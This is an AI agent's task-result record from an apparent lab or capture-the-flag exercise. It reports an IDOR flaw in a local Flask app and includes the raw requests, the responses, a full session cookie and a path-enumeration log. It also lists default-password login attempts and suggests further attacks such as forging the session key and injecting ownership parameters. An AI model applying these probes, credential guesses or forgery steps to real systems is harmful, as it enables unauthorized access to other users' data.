@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: submit_task_result
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"submit_task_result","evidence_ids":["idor_other_user_draft_a8","idor_diff_a8"],"identifier":"submit_idor_attempt8","summary":"IDOR 越权成立。本 attempt 重采四包并仅引用本 attempt 新建的两条证据。\n\n【契约 1】idor_other_user_draft → 证据 idor_other_user_draft_a8（http_exchange，含 \"admin_draft\"）\nGET /edit_draft/1 HTTP/1.1\nHost: 127.0.0.1:5003\nCookie: session=.eJwlzjkO...(普通账号 raideruser01)\n→ HTTP/1.1 200 OK / Server: Werkzeug/3.0.6 Python/3.8.17 / Content-Type: text/html; charset=utf-8 / Content-Length: 1869\n正文：`\u003cinput class=\"form-control form-control-lg\" id=\"title\" maxlength=\"100\" minlength=\"1\" name=\"title\" required type=\"text\" value=\"admin_draft\"\u003e`，content textarea 为空。\n\n【契约 2】idor_response_diff → 证据 idor_diff_a8（http_exchange，含 \"admin_draft\"）\n同一会话 concurrent=1 四包，Results Summary Table：\n1 | /edit_draft/1  | 200 | 1869 | title=admin_draft（非本账号）\n2 | /edit_draft/2  | 200 | 1970 | title=\"raideruser01 baseline draft\", content=\"Baseline draft created by raideruser01 for IDOR testing. marker=raideruser01-baseline\"\n3 | /edit_draft/99 | 404 | 207\n4 | /admin/drafts  | 200 | 1370 | `\u003ctitle\u003eadmin's Drafts\u003c/title\u003e`、`\u003ch3\u003eadmin_draft\u003c/h3\u003e\u003ca href=\"/edit_draft/1\"\u003e`\nstatus_code_distribution={\"200\":3,\"404\":1}，transport_error_count=0\noutput_file=.../temp/http-results-1962582937.txt\nartifact=.../task_plan-task63c3fdc6.../tool_calls/1_do_http_request_a8_four_packets/combined_output.txt\n\n判定：200/404 分界来自对象存在性而非会话失效；同为 200 的 /edit_draft/1(1869) 与 /edit_draft/2(1970) 渲染不同属主的不同对象（差 101 字节）；/admin/drafts 对普通账号返回 200 而非 403。水平 IDOR 与垂直越权同时成立。\n\n【已完成的排除（前序 attempt，有区分力）】\n- /edit_draft/1-60 仅 1、2 存在，其余 404（45 包全 404）\n- POST /edit_draft/1（content 为空=原状）→ 200 重新渲染，未 403，写路径同缺属主校验，未造成数据变更\n- /admin/{profile,settings,secrets,flag,dashboard,notes,users,logs,debug,config,admin,draft,panel} 及顶层 /notes /secret /secrets /config /settings /internal /backup /export 全 404\n- keyword=flag 扫描 /edit_draft/1（2058 字节）未命中，admin_draft 正文确为空\n- admin/admin、admin/password 登录失败（200 + Invalid username or password + 清 session）\n\n【移交 flag_retrieval】admin_draft（id=1）标题为 admin_draft、正文为空；flag 不在标题/正文/列表/管理子路由。建议方向：创建草稿注入 owner/user 参数、/edit_draft POST 改写属主、Flask session 签名密钥弱可伪造、注册流程字段影响 admin。\n可复用：普通用户 Cookie session=.eJwlzjkOwkAMAMC_bE2xh7325jORT0GbkArxdyLRTzGfsucR57Ns7-OKR9lfXraiabwYzT0kcQ1qYkxmLWYiEoEDTQ7rrtA75qhLuIUoQL1Ft-oBTXMimEqwV-BKgYgLMym8p3vmEB9MCKwC4nyjubCG1nJHrjOO_2aU7w87yjB-.axTwYw.2VfkHzjeYMYaNU6dw1Ss4_Gc-JA；对象 ID=1(admin_draft)、ID=2(自有)。\n\n未读取本地文件、未使用 Docker 接口、未访问范围外网络。"}
+```
+
